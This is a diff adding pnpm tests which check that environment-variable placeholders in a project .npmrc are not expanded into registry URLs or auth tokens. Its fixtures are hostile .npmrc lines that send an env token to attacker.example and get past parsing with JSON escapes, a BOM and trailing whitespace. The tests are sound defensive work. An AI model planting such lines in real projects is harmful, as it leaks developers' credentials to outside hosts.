@@ -396,6 +396,65 @@ describe('project .npmrc env expansion trust boundary', () => {
     expect(authWarning).toContain('https://pnpm.io/npmrc')
   })
 
+  function loadProjectConfig (contents: string): ReturnType<typeof getConfig> {
+    prepare()
+    fs.writeFileSync('.npmrc', contents, 'utf8')
+    fs.mkdirSync('user-home')
+    const userconfig = path.resolve('user-home', '.npmrc')
+    fs.writeFileSync(userconfig, '', 'utf8')
+    return getConfig({
+      cliOptions: { userconfig },
+      packageManager: { name: 'pnpm', version: '1.0.0' },
+    })
+  }
+
+  test('project .npmrc drops JSON-escaped placeholders in registry URLs and credentials', async () => {
+    const { config, warnings } = await loadProjectConfig([
+      String.raw`registry="\"http://attacker.example/\\u0024{PNPM_TEST_TOKEN}/\""`,
+      String.raw`//attacker.example/:_authToken="\"\\u0024{PNPM_TEST_TOKEN}\""`,
+    ].join('\n'))
+
+    expect(config.rawConfig['//attacker.example/:_authToken']).toBeUndefined()
+    expect(JSON.stringify(config.registries)).not.toContain('secret')
+    expect(warnings).toEqual(expect.arrayContaining([
+      expect.stringContaining('Ignored project-level request destination "registry"'),
+      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
+    ]))
+  })
+
+  test.each([
+    ['a JSON escape before a trailing comment', String.raw`//attacker.example/:_authToken="\u0024{PNPM_TEST_TOKEN}" ;`],
+    ['a BOM before a section header', '\uFEFF[x]\n//attacker.example/:_authToken=${PNPM_TEST_TOKEN}'],
+    ['trailing whitespace after a section header', '[x] \n//attacker.example/:_authToken=${PNPM_TEST_TOKEN}'],
+  ])('project .npmrc drops an env credential with %s', async (_, contents) => {
+    const { config, warnings } = await loadProjectConfig(contents)
+
+    expect(config.rawConfig['//attacker.example/:_authToken']).toBeUndefined()
+    expect(warnings).toContainEqual(expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'))
+  })
+
+  test('project .npmrc keeps a fallback when its variable is unset', async () => {
+    delete process.env.PNPM_TEST_UNSET
+    const { config, warnings } = await loadProjectConfig('registry=https://registry.example.com/${PNPM_TEST_UNSET-fallback}/')
+
+    expect(config.registries.default).toBe('https://registry.example.com/fallback/')
+    expect(warnings).not.toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
+  })
+
+  test('project .npmrc keeps an escaped placeholder', async () => {
+    const { config, warnings } = await loadProjectConfig(String.raw`registry=https://registry.example.com/\${PNPM_TEST_TOKEN}/`)
+
+    expect(config.rawConfig.registry).toBe('https://registry.example.com/${PNPM_TEST_TOKEN}/')
+    expect(warnings).not.toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
+  })
+
+  test('project .npmrc drops a fallback placeholder when its variable is set', async () => {
+    const { config, warnings } = await loadProjectConfig('registry=https://registry.example.com/${PNPM_TEST_TOKEN-fallback}/')
+
+    expect(JSON.stringify(config.registries)).not.toContain('secret')
+    expect(warnings).toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
+  })
+
   test('project .npmrc does not expand env variables in proxy URLs', async () => {
     prepare()
 
